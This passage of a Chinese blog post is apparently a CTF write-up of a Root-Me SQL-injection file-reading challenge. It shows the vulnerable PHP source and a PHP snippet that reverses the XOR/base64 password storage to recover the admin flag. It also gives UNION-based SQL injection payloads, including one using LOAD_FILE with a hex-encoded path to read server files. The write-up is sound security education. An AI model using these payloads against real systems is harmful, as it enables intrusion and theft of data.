+<span class="token function">define</span><span class="token punctuation">(</span><span class="token string">'SQL_P'</span><span class="token punctuation">,</span>         <span class="token string">'dOJLsrbyas3ZdrNqnhx'</span><span class="token punctuation">)</span><span class="token punctuation">;</span>
+
+
+<span class="token keyword">function</span> <span class="token function">stringxor</span><span class="token punctuation">(</span><span class="token variable">$o1</span><span class="token punctuation">,</span> <span class="token variable">$o2</span><span class="token punctuation">)</span> <span class="token punctuation">{</span>
+    <span class="token variable">$res</span> <span class="token operator">=</span> <span class="token string">''</span><span class="token punctuation">;</span>
+    <span class="token keyword">for</span><span class="token punctuation">(</span><span class="token variable">$i</span><span class="token operator">=</span><span class="token number">0</span><span class="token punctuation">;</span><span class="token variable">$i</span><span class="token operator">&lt;</span><span class="token function">strlen</span><span class="token punctuation">(</span><span class="token variable">$o1</span><span class="token punctuation">)</span><span class="token punctuation">;</span><span class="token variable">$i</span><span class="token operator">++</span><span class="token punctuation">)</span>
+        <span class="token variable">$res</span> <span class="token punctuation">.</span><span class="token operator">=</span> <span class="token function">chr</span><span class="token punctuation">(</span><span class="token function">ord</span><span class="token punctuation">(</span><span class="token variable">$o1</span><span class="token punctuation">[</span><span class="token variable">$i</span><span class="token punctuation">]</span><span class="token punctuation">)</span> <span class="token operator">^</span> <span class="token function">ord</span><span class="token punctuation">(</span><span class="token variable">$o2</span><span class="token punctuation">[</span><span class="token variable">$i</span><span class="token punctuation">]</span><span class="token punctuation">)</span><span class="token punctuation">)</span><span class="token punctuation">;</span>        
+    <span class="token keyword">return</span> <span class="token variable">$res</span><span class="token punctuation">;</span>
+<span class="token punctuation">}</span>
+
+<span class="token variable">$key</span> <span class="token operator">=</span> <span class="token string">"c92fcd618967933ac463feb85ba00d5a7ae52842"</span><span class="token punctuation">;</span>
+
+
+<span class="token function">mysql_connect</span><span class="token punctuation">(</span><span class="token constant">SQL_HOST</span><span class="token punctuation">,</span> <span class="token constant">SQL_LOGIN</span><span class="token punctuation">,</span> <span class="token constant">SQL_P</span><span class="token punctuation">)</span> <span class="token keyword">or</span> <span class="token function">exit</span><span class="token punctuation">(</span><span class="token string">'MySQL connection error !'</span><span class="token punctuation">)</span><span class="token punctuation">;</span>
+<span class="token function">mysql_select_db</span><span class="token punctuation">(</span><span class="token constant">SQL_DB</span><span class="token punctuation">)</span> <span class="token keyword">or</span> <span class="token keyword">die</span><span class="token punctuation">(</span><span class="token string">"Database selection error !"</span><span class="token punctuation">)</span><span class="token punctuation">;</span>
+
+<span class="token keyword">if</span> <span class="token punctuation">(</span> <span class="token operator">!</span> <span class="token function">isset</span><span class="token punctuation">(</span><span class="token variable">$_GET</span><span class="token punctuation">[</span><span class="token string">'action'</span><span class="token punctuation">]</span><span class="token punctuation">)</span> <span class="token punctuation">)</span> <span class="token variable">$_GET</span><span class="token punctuation">[</span><span class="token string">'action'</span><span class="token punctuation">]</span><span class="token operator">=</span><span class="token string">"login"</span><span class="token punctuation">;</span>
+
+<span class="token keyword">if</span><span class="token punctuation">(</span><span class="token variable">$_GET</span><span class="token punctuation">[</span><span class="token string">'action'</span><span class="token punctuation">]</span> <span class="token operator">==</span> <span class="token string">"login"</span><span class="token punctuation">)</span><span class="token punctuation">{</span>
+        <span class="token keyword">print</span> '<span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>form</span> <span class="token attr-name">METHOD</span><span class="token attr-value"><span class="token punctuation">=</span><span class="token punctuation">"</span>POST<span class="token punctuation">"</span></span><span class="token punctuation">></span></span></span>
+                <span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>p</span><span class="token punctuation">></span></span></span><span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>label</span><span class="token style-attr language-css"><span class="token attr-name"> <span class="token attr-name">style</span></span><span class="token punctuation">="</span><span class="token attr-value"><span class="token property">display</span><span class="token punctuation">:</span>inline-block<span class="token punctuation">;</span><span class="token property">width</span><span class="token punctuation">:</span><span class="token number">100</span>px<span class="token punctuation">;</span></span><span class="token punctuation">"</span></span><span class="token punctuation">></span></span></span>Login <span class="token punctuation">:</span> <span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;/</span>label</span><span class="token punctuation">></span></span></span><span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>input</span> <span class="token attr-name">type</span><span class="token attr-value"><span class="token punctuation">=</span><span class="token punctuation">"</span>text<span class="token punctuation">"</span></span> <span class="token attr-name">name</span><span class="token attr-value"><span class="token punctuation">=</span><span class="token punctuation">"</span>username<span class="token punctuation">"</span></span> <span class="token punctuation">/></span></span></span><span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;/</span>p</span><span class="token punctuation">></span></span></span>
+                <span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>p</span><span class="token punctuation">></span></span></span><span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>label</span><span class="token style-attr language-css"><span class="token attr-name"> <span class="token attr-name">style</span></span><span class="token punctuation">="</span><span class="token attr-value"><span class="token property">display</span><span class="token punctuation">:</span>inline-block<span class="token punctuation">;</span><span class="token property">width</span><span class="token punctuation">:</span><span class="token number">100</span>px<span class="token punctuation">;</span></span><span class="token punctuation">"</span></span><span class="token punctuation">></span></span></span>Password <span class="token punctuation">:</span> <span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;/</span>label</span><span class="token punctuation">></span></span></span><span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>input</span> <span class="token attr-name">type</span><span class="token attr-value"><span class="token punctuation">=</span><span class="token punctuation">"</span>password<span class="token punctuation">"</span></span> <span class="token attr-name">name</span><span class="token attr-value"><span class="token punctuation">=</span><span class="token punctuation">"</span>password<span class="token punctuation">"</span></span> <span class="token punctuation">/></span></span></span><span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;/</span>p</span><span class="token punctuation">></span></span></span>
+                <span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>p</span><span class="token punctuation">></span></span></span><span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>input</span> <span class="token attr-name">value</span><span class="token attr-value"><span class="token punctuation">=</span>submit</span> <span class="token attr-name">type</span><span class="token attr-value"><span class="token punctuation">=</span>submit</span> <span class="token punctuation">/></span></span></span><span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;/</span>p</span><span class="token punctuation">></span></span></span>
+                <span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;/</span>form</span><span class="token punctuation">></span></span></span>'<span class="token punctuation">;</span>
+
+  <span class="token keyword">if</span><span class="token punctuation">(</span><span class="token function">isset</span><span class="token punctuation">(</span><span class="token variable">$_POST</span><span class="token punctuation">[</span><span class="token string">'username'</span><span class="token punctuation">]</span><span class="token punctuation">,</span> <span class="token variable">$_POST</span><span class="token punctuation">[</span><span class="token string">'password'</span><span class="token punctuation">]</span><span class="token punctuation">)</span> <span class="token operator">&amp;&amp;</span> <span class="token operator">!</span><span class="token function">empty</span><span class="token punctuation">(</span><span class="token variable">$_POST</span><span class="token punctuation">[</span><span class="token string">'username'</span><span class="token punctuation">]</span><span class="token punctuation">)</span> <span class="token operator">&amp;&amp;</span> <span class="token operator">!</span><span class="token function">empty</span><span class="token punctuation">(</span><span class="token variable">$_POST</span><span class="token punctuation">[</span><span class="token string">'password'</span><span class="token punctuation">]</span><span class="token punctuation">)</span><span class="token punctuation">)</span>
+  <span class="token punctuation">{</span>
+    <span class="token variable">$user</span> <span class="token operator">=</span> <span class="token function">mysql_real_escape_string</span><span class="token punctuation">(</span><span class="token function">strtolower</span><span class="token punctuation">(</span><span class="token variable">$_POST</span><span class="token punctuation">[</span><span class="token string">'username'</span><span class="token punctuation">]</span><span class="token punctuation">)</span><span class="token punctuation">)</span><span class="token punctuation">;</span>
+    <span class="token variable">$pass</span> <span class="token operator">=</span> <span class="token function">sha1</span><span class="token punctuation">(</span><span class="token variable">$_POST</span><span class="token punctuation">[</span><span class="token string">'password'</span><span class="token punctuation">]</span><span class="token punctuation">)</span><span class="token punctuation">;</span>
+
+    <span class="token variable">$result</span> <span class="token operator">=</span> <span class="token function">mysql_query</span><span class="token punctuation">(</span><span class="token string">"SELECT member_password FROM member WHERE member_login='"</span><span class="token punctuation">.</span><span class="token variable">$user</span><span class="token punctuation">.</span><span class="token string">"'"</span><span class="token punctuation">)</span><span class="token punctuation">;</span>
+    <span class="token keyword">if</span><span class="token punctuation">(</span><span class="token function">mysql_num_rows</span><span class="token punctuation">(</span><span class="token variable">$result</span><span class="token punctuation">)</span> <span class="token operator">==</span> <span class="token number">1</span><span class="token punctuation">)</span>
+    <span class="token punctuation">{</span>
+      <span class="token variable">$data</span> <span class="token operator">=</span> <span class="token function">mysql_fetch_array</span><span class="token punctuation">(</span><span class="token variable">$result</span><span class="token punctuation">)</span><span class="token punctuation">;</span>
+      <span class="token keyword">if</span><span class="token punctuation">(</span><span class="token variable">$pass</span> <span class="token operator">==</span> <span class="token function">stringxor</span><span class="token punctuation">(</span><span class="token variable">$key</span><span class="token punctuation">,</span> <span class="token function">base64_decode</span><span class="token punctuation">(</span><span class="token variable">$data</span><span class="token punctuation">[</span><span class="token string">'member_password'</span><span class="token punctuation">]</span><span class="token punctuation">)</span><span class="token punctuation">)</span><span class="token punctuation">)</span><span class="token punctuation">{</span>
+                                <span class="token comment" spellcheck="true">// authentication success</span>
+                                <span class="token keyword">print</span> <span class="token string">"&lt;p>Authentication success !!&lt;/p>"</span><span class="token punctuation">;</span>
+                                <span class="token keyword">if</span> <span class="token punctuation">(</span><span class="token variable">$user</span> <span class="token operator">==</span> <span class="token string">"admin"</span><span class="token punctuation">)</span>
+                                    <span class="token keyword">print</span> <span class="token string">"&lt;p>Yeah !!! You're admin ! Use this password to complete this challenge.&lt;/p>"</span><span class="token punctuation">;</span>
+                                <span class="token keyword">else</span> 
+                                    <span class="token keyword">print</span> <span class="token string">"&lt;p>But... you're not admin !&lt;/p>"</span><span class="token punctuation">;</span>
+      <span class="token punctuation">}</span>
+      <span class="token keyword">else</span><span class="token punctuation">{</span>
+                                <span class="token comment" spellcheck="true">// authentication failed</span>
+        <span class="token keyword">print</span> <span class="token string">"&lt;p>Authentication failed !&lt;/p>"</span><span class="token punctuation">;</span>
+      <span class="token punctuation">}</span>
+    <span class="token punctuation">}</span>
+    <span class="token keyword">else</span><span class="token punctuation">{</span>
+      <span class="token keyword">print</span> <span class="token string">"&lt;p>User not found !&lt;/p>"</span><span class="token punctuation">;</span>
+    <span class="token punctuation">}</span>
+  <span class="token punctuation">}</span>
+<span class="token punctuation">}</span>
+
+<span class="token keyword">if</span><span class="token punctuation">(</span><span class="token variable">$_GET</span><span class="token punctuation">[</span><span class="token string">'action'</span><span class="token punctuation">]</span> <span class="token operator">==</span> <span class="token string">"members"</span><span class="token punctuation">)</span><span class="token punctuation">{</span>
+  <span class="token keyword">if</span><span class="token punctuation">(</span><span class="token function">isset</span><span class="token punctuation">(</span><span class="token variable">$_GET</span><span class="token punctuation">[</span><span class="token string">'id'</span><span class="token punctuation">]</span><span class="token punctuation">)</span> <span class="token operator">&amp;&amp;</span> <span class="token operator">!</span><span class="token function">empty</span><span class="token punctuation">(</span><span class="token variable">$_GET</span><span class="token punctuation">[</span><span class="token string">'id'</span><span class="token punctuation">]</span><span class="token punctuation">)</span><span class="token punctuation">)</span>
+  <span class="token punctuation">{</span>
+                <span class="token comment" spellcheck="true">// secure ID variable</span>
+    <span class="token variable">$id</span> <span class="token operator">=</span> <span class="token function">mysql_real_escape_string</span><span class="token punctuation">(</span><span class="token variable">$_GET</span><span class="token punctuation">[</span><span class="token string">'id'</span><span class="token punctuation">]</span><span class="token punctuation">)</span><span class="token punctuation">;</span>
+    <span class="token variable">$result</span> <span class="token operator">=</span> <span class="token function">mysql_query</span><span class="token punctuation">(</span><span class="token string">"SELECT * FROM member WHERE member_id=$id"</span><span class="token punctuation">)</span> <span class="token keyword">or</span> <span class="token keyword">die</span><span class="token punctuation">(</span><span class="token function">mysql_error</span><span class="token punctuation">(</span><span class="token punctuation">)</span><span class="token punctuation">)</span><span class="token punctuation">;</span>
+
+    <span class="token keyword">if</span><span class="token punctuation">(</span><span class="token function">mysql_num_rows</span><span class="token punctuation">(</span><span class="token variable">$result</span><span class="token punctuation">)</span> <span class="token operator">==</span> <span class="token number">1</span><span class="token punctuation">)</span>
+    <span class="token punctuation">{</span>
+      <span class="token variable">$data</span> <span class="token operator">=</span> <span class="token function">mysql_fetch_array</span><span class="token punctuation">(</span><span class="token variable">$result</span><span class="token punctuation">)</span><span class="token punctuation">;</span>
+      <span class="token keyword">print</span> <span class="token string">"ID : "</span><span class="token punctuation">.</span><span class="token variable">$data</span><span class="token punctuation">[</span><span class="token string">"member_id"</span><span class="token punctuation">]</span><span class="token punctuation">.</span><span class="token string">"&lt;br />"</span><span class="token punctuation">;</span>
+      <span class="token keyword">print</span> <span class="token string">"Username : "</span><span class="token punctuation">.</span><span class="token variable">$data</span><span class="token punctuation">[</span><span class="token string">"member_login"</span><span class="token punctuation">]</span><span class="token punctuation">.</span><span class="token string">"&lt;br />"</span><span class="token punctuation">;</span>
+      <span class="token keyword">print</span> <span class="token string">"Email : "</span><span class="token punctuation">.</span><span class="token variable">$data</span><span class="token punctuation">[</span><span class="token string">"member_email"</span><span class="token punctuation">]</span><span class="token punctuation">.</span><span class="token string">"&lt;br />"</span><span class="token punctuation">;</span>  
+    <span class="token punctuation">}</span>
+                <span class="token keyword">else</span><span class="token punctuation">{</span>
+                        <span class="token keyword">print</span> <span class="token string">"no result found"</span><span class="token punctuation">;</span>
+                <span class="token punctuation">}</span>
+  <span class="token punctuation">}</span>
+  <span class="token keyword">else</span><span class="token punctuation">{</span>
+    <span class="token variable">$result</span> <span class="token operator">=</span> <span class="token function">mysql_query</span><span class="token punctuation">(</span><span class="token string">"SELECT * FROM member"</span><span class="token punctuation">)</span><span class="token punctuation">;</span>
+    <span class="token keyword">while</span> <span class="token punctuation">(</span><span class="token variable">$row</span> <span class="token operator">=</span> <span class="token function">mysql_fetch_assoc</span><span class="token punctuation">(</span><span class="token variable">$result</span><span class="token punctuation">)</span><span class="token punctuation">)</span> <span class="token punctuation">{</span>
+      <span class="token keyword">print</span> <span class="token string">"&lt;p>&lt;a href=\"?action=members&amp;id="</span><span class="token punctuation">.</span><span class="token variable">$row</span><span class="token punctuation">[</span><span class="token string">'member_id'</span><span class="token punctuation">]</span><span class="token punctuation">.</span><span class="token string">"\">"</span><span class="token punctuation">.</span><span class="token variable">$row</span><span class="token punctuation">[</span><span class="token string">'member_login'</span><span class="token punctuation">]</span><span class="token punctuation">.</span><span class="token string">"&lt;/a>&lt;/p>"</span><span class="token punctuation">;</span>
+    <span class="token punctuation">}</span>
+  <span class="token punctuation">}</span>
+<span class="token punctuation">}</span>
+
+<span class="token delimiter">?></span>
+<span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;/</span>body</span><span class="token punctuation">></span></span></span>
+<span class="token markup"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;/</span>html</span><span class="token punctuation">></span></span></span><span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+<hr>
+<h2 id="密码解密"><a href="#密码解密" class="headerlink" title="密码解密"></a>密码解密</h2><p>从源码可知，我们从页面输入的密码会经过三个处理步骤再存储到数据库：</p>
+<ul>
+<li><code>sha1</code> 加密</li>
+<li>通过自定义函数 <code>stringxor</code> 与 <code>$key = "c92fcd618967933ac463feb85ba00d5a7ae52842"</code> 做异或运算</li>
+<li><code>base64</code> 编码</li>
+</ul>
+<p>在前面已知 <code>admin</code> 被加密的密码是 <code>VA5QA1cCVQgPXwEAXwZVVVsHBgtfUVBaV1QEAwIFVAJWAwBRC1tRVA==</code> ，根据这些步骤做逆运算即可得到真正的密码。</p>
+<p>由于异或运算重复计算一次就是逆运算，因此可以利用 index.php 源码，构造这样的 PHP 代码进行 Base64 和 异或运算 的解码逻辑：</p>
+<pre class="line-numbers language-php"><code class="language-php"><span class="token delimiter">&lt;?php</span>
+<span class="token keyword">function</span> <span class="token function">stringxor</span><span class="token punctuation">(</span><span class="token variable">$o1</span><span class="token punctuation">,</span> <span class="token variable">$o2</span><span class="token punctuation">)</span> <span class="token punctuation">{</span>
+    <span class="token variable">$res</span> <span class="token operator">=</span> <span class="token string">''</span><span class="token punctuation">;</span>
+    <span class="token keyword">for</span><span class="token punctuation">(</span><span class="token variable">$i</span><span class="token operator">=</span><span class="token number">0</span><span class="token punctuation">;</span><span class="token variable">$i</span><span class="token operator">&lt;</span><span class="token function">strlen</span><span class="token punctuation">(</span><span class="token variable">$o1</span><span class="token punctuation">)</span><span class="token punctuation">;</span><span class="token variable">$i</span><span class="token operator">++</span><span class="token punctuation">)</span>
+        <span class="token variable">$res</span> <span class="token punctuation">.</span><span class="token operator">=</span> <span class="token function">chr</span><span class="token punctuation">(</span><span class="token function">ord</span><span class="token punctuation">(</span><span class="token variable">$o1</span><span class="token punctuation">[</span><span class="token variable">$i</span><span class="token punctuation">]</span><span class="token punctuation">)</span> <span class="token operator">^</span> <span class="token function">ord</span><span class="token punctuation">(</span><span class="token variable">$o2</span><span class="token punctuation">[</span><span class="token variable">$i</span><span class="token punctuation">]</span><span class="token punctuation">)</span><span class="token punctuation">)</span><span class="token punctuation">;</span>        
+    <span class="token keyword">return</span> <span class="token variable">$res</span><span class="token punctuation">;</span>
+<span class="token punctuation">}</span>
+<span class="token variable">$key</span><span class="token operator">=</span><span class="token string">"c92fcd618967933ac463feb85ba00d5a7ae52842"</span><span class="token punctuation">;</span>
+<span class="token keyword">echo</span> <span class="token function">stringxor</span><span class="token punctuation">(</span><span class="token variable">$key</span><span class="token punctuation">,</span> <span class="token function">base64_decode</span><span class="token punctuation">(</span><span class="token string">"VA5QA1cCVQgPXwEAXwZVVVsHBgtfUVBaV1QEAwIFVAJWAwBRC1tRVA=="</span><span class="token punctuation">)</span><span class="token punctuation">)</span><span class="token punctuation">;</span>
+<span class="token delimiter">?></span><span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+<p>任意找一个在线 PHP 环境执行这段代码（如 <a target="_blank" rel="noopener" href="http://www.dooccn.com/php/">http://www.dooccn.com/php/</a>），</p>
+<p>得到 <code>77be4fc97f77f5f48308942bb6e32aacabed9cef</code> ，即这是 sha1 加密后的值。</p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-file-reading/imgs/11.png"></p>
+<p>最后再找一个 sha1 在线解码平台（如 <a target="_blank" rel="noopener" href="https://www.sha1online.org/">https://www.sha1online.org/</a>）对其逆向暴力破解，得到真正的密码 <code>superpassword</code> 。</p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-file-reading/imgs/12.png"></p>
+<hr>
+<h2 id="完成挑战"><a href="#完成挑战" class="headerlink" title="完成挑战"></a>完成挑战</h2><p>使用账号 <code>admin</code> 和密码 <code>superpassword</code> 登陆，知道这个密码就是 <code>flag</code> ，完成挑战。</p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-file-reading/imgs/13.png"></p>
+<hr>
+<h2 id="附：通过-UNION-读取-index-页面源码"><a href="#附：通过-UNION-读取-index-页面源码" class="headerlink" title="附：通过 UNION 读取 index 页面源码"></a>附：通过 UNION 读取 index 页面源码</h2><p>即使不使用 sqlmap 的 <code>--file-read</code> ，也是可以读取到 <code>index.php</code> 文件的内容的。</p>
+<p>这里要利用最开始通过 sqlmap 得到的 UNION 漏洞：</p>
+<pre class="line-numbers language-shell"><code class="language-shell">---
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 4 columns
+    Payload: action=members&id=-8544 UNION ALL SELECT NULL,CONCAT(0x7178627171,0x5978584957435676765770754d7146467161426b7448577759637646646a44457458776c4975444b,0x716a627671),NULL,NULL--
+---<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+<p>先测试一下这个漏洞的探针效果：</p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-file-reading/imgs/14.png"></p>
+<p>在 Mysql 中读取文件的函数为 <code>LOAD_FILE</code> ，只要把文件路径传参进去，就会返回文件内容。</p>
+<p>因此我们可以把探针的 CONCAT 函数替换掉，改造成这样的 payload ：</p>
+<pre class="line-numbers language-sql"><code class="language-sql"><span class="token operator">-</span><span class="token number">8544</span> <span class="token keyword">UNION</span> <span class="token keyword">ALL</span> <span class="token keyword">SELECT</span> <span class="token boolean">NULL</span><span class="token punctuation">,</span>LOAD_FILE<span class="token punctuation">(</span><span class="token string">"/challenge/web-serveur/ch31/index.php"</span><span class="token punctuation">)</span><span class="token punctuation">,</span><span class="token boolean">NULL</span><span class="token punctuation">,</span><span class="token boolean">NULL</span><span class="token comment" spellcheck="true">--</span><span aria-hidden="true" class="line-numbers-rows"><span></span></span></code></pre>
+<p>但是这个 payload 无法直接使用，测试发现原因是引号 <code>"</code>、<code>'</code> 和文件路径符 <code>/</code> 不能被直接注入：</p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-file-reading/imgs/15.png"></p>
+<p>不过符号问题可以很简单绕过，只需要把 <code>/challenge/web-serveur/ch31/index.php</code> 编码成 16 进制再传参即可。</p>
+<p>可以使用 Burp Suite -&gt; Decoder 进行编码，得到 ：</p>
+<p><code>2f6368616c6c656e67652f7765622d736572766575722f636833312f696e6465782e706870</code> 。</p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-file-reading/imgs/16.png"></p>
+<p>将其作为 <code>LOAD_FILE</code> 的参数（因为是 16 进制，注意前面要补 <code>0x</code> 声明），重新构造 payload 如下：</p>
+<pre class="line-numbers language-sql"><code class="language-sql"><span class="token operator">-</span><span class="token number">8544</span> <span class="token keyword">UNION</span> <span class="token keyword">ALL</span> <span class="token keyword">SELECT</span> <span class="token boolean">NULL</span><span class="token punctuation">,</span>LOAD_FILE<span class="token punctuation">(</span><span class="token number">0x2f6368616c6c656e67652f7765622d736572766575722f636833312f696e6465782e706870</span><span class="token punctuation">)</span><span class="token punctuation">,</span><span class="token boolean">NULL</span><span class="token punctuation">,</span><span class="token boolean">NULL</span><span class="token comment" spellcheck="true">--</span><span aria-hidden="true" class="line-numbers-rows"><span></span></span></code></pre>
+<p>执行这个 payload ，成功得到 <code>index.php</code> 页面的文件源码（注意要在浏览器的开发者工具里面看）：</p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-file-reading/imgs/17.png"></p>
+<hr>
+<h2 id="答案下载"><a href="#答案下载" class="headerlink" title="答案下载"></a>答案下载</h2><ul>
+<li>payload: <a href="./payload">下载</a></li>
+<li>flag: <a href="./flagzip">下载</a></li>
+</ul>
+<blockquote>
+<p>flag 下载后的 flagzip 的文件需要手动更改后缀为 <code>*.zip</code>，然后解压即可（为了避免直接刷答案）</p>
+</blockquote>
+<script>
+        document.querySelectorAll('.github-emoji')
+          .forEach(el => {
+            if (!el.dataset.src) { return; }
+            const img = document.createElement('img');
+            img.style = 'display:none !important;';
+            img.src = el.dataset.src;
+            img.addEventListener('error', () => {
+              img.remove();
+              el.style.color = 'inherit';
+              el.style.backgroundImage = 'none';
+              el.style.background = 'none';
+            });
+            img.addEventListener('load', () => {
+              img.remove();
+            });
+            document.body.appendChild(img);
+          });
+      </script></div>
+    
+    <div id="article-extras">
+      
+
+  <section class="reprint" id="reprint-statement" aria-labelledby="reprint-title">
+    <h2 id="reprint-title">转载声明</h2>
+    <p>作者 <a href="/about/">EXP</a></p>
+    <p>原文 <a data-canonical href="https://exp-blog.com/safe/ctf/rootme/web-server/sql-injection-file-reading/">https://exp-blog.com/safe/ctf/rootme/web-server/sql-injection-file-reading/</a></p>
+    
+      <p>本文采用 <a target="_blank" href="https://creativecommons.org/licenses/by/4.0/deed.zh" rel="license noopener">CC BY 4.0</a>。</p>
+    
+  </section>
+
+
+      
+        
+        
+          <section class="reward" aria-labelledby="reward-title">
+            <h2 id="reward-title">你的赏识是我前进的动力</h2>
+            <div class="reward-tabs" role="tablist" aria-label="打赏方式">
+              
+                <button type="button" role="tab" id="reward-tab-alipay"
+                  aria-controls="reward-panel-alipay" aria-selected="true"
+                  tabindex="0" data-reward-method="alipay">支付宝</button>
+              
+                <button type="button" role="tab" id="reward-tab-wechat"
+                  aria-controls="reward-panel-wechat" aria-selected="false"
+                  tabindex="-1" data-reward-method="wechat">微信</button>
+              
+                <button type="button" role="tab" id="reward-tab-kofi"
+                  aria-controls="reward-panel-kofi" aria-selected="false"
+                  tabindex="-1" data-reward-method="kofi">Coffee</button>
+              
+            </div>
+            
+              <div role="tabpanel" id="reward-panel-alipay" aria-labelledby="reward-tab-alipay" >
+                <img src="/medias/reward/alipay.png" alt="支付宝打赏二维码" loading="lazy">
+                <p class="reward-label">支付宝</p>
+              </div>
+            
+              <div role="tabpanel" id="reward-panel-wechat" aria-labelledby="reward-tab-wechat" hidden>
+                <img src="/medias/reward/wechat.png" alt="微信打赏二维码" loading="lazy">
+                <p class="reward-label">微信</p>
+              </div>
+            
+              <div role="tabpanel" id="reward-panel-kofi" aria-labelledby="reward-tab-kofi" hidden>
+                <img src="/medias/reward/kofi.png" alt="Coffee打赏二维码" loading="lazy">
+                <p class="reward-label">Coffee</p>
+              </div>
+            
+          </section>
+        
+      
+      
+
+  <aside class="ad-card" aria-label="广告">
+    <span class="ad-label">广告</span>
+    <div class="ad-content">
+    
+      <ins class="adsbygoogle" style="display:block" data-ad-client="ca-pub-4642672915857408"
+        data-ad-slot="1280613842" data-ad-format="auto" data-full-width-responsive="true"></ins>
+      <script>(window.adsbygoogle = window.adsbygoogle || []).push({});</script>
+    
+    </div>
+  </aside>
+
+
+      
+        
+<section id="comments" data-repo="lyy289065406/exp-blog"
+  data-issue-term="/safe/ctf/rootme/web-server/sql-injection-file-reading/" >
+  <h2>评论</h2>
+  
+  <div class="comment-actions">
+    <a href="https://github.com/lyy289065406/exp-blog/issues/new?title=%2Fsafe%2Fctf%2Frootme%2Fweb-server%2Fsql-injection-file-reading%2F&amp;body=%E3%80%90Root-Me%E3%80%91%20SQL%20injection%20-%20file%20reading%0A%0Ahttps%3A%2F%2Fexp-blog.com%2Fsafe%2Fctf%2Frootme%2Fweb-server%2Fsql-injection-file-reading%2F" target="_blank" rel="noopener">在 GitHub 发表评论</a>
+    <a href="https://github.com/lyy289065406/exp-blog/issues?q=%22%2Fsafe%2Fctf%2Frootme%2Fweb-server%2Fsql-injection-file-reading%2F%22" target="_blank" rel="noopener">查看讨论归档</a>
+  </div>
+  <div id="comment-widget"></div>
+</section>
+
+      
+    </div>
+  </article>
+  
+    <aside class="toc" id="outline">
+      <h2>本文目录</h2>
+      <div id="outline-body"><ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%89%BE%E5%88%B0%E6%B3%A8%E5%85%A5%E7%82%B9"><span class="toc-text">找到注入点</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%8B%96%E5%BA%93"><span class="toc-text">拖库</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E8%8E%B7%E5%8F%96%E6%95%B0%E6%8D%AE%E5%BA%93"><span class="toc-text">获取数据库</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E8%8E%B7%E5%8F%96%E6%95%B0%E6%8D%AE%E8%A1%A8"><span class="toc-text">获取数据表</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E8%8E%B7%E5%8F%96%E8%A1%A8%E7%BB%93%E6%9E%84"><span class="toc-text">获取表结构</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E8%8E%B7%E5%8F%96%E8%A1%A8%E6%95%B0%E6%8D%AE"><span class="toc-text">获取表数据</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E8%AF%BB%E5%8F%96-index-%E9%A1%B5%E9%9D%A2%E7%9A%84%E6%BA%90%E7%A0%81%E6%96%87%E4%BB%B6"><span class="toc-text">读取 index 页面的源码文件</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E6%8E%A8%E6%B5%8B%E6%96%87%E4%BB%B6%E7%BB%9D%E5%AF%B9%E8%B7%AF%E5%BE%84"><span class="toc-text">推测文件绝对路径</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" 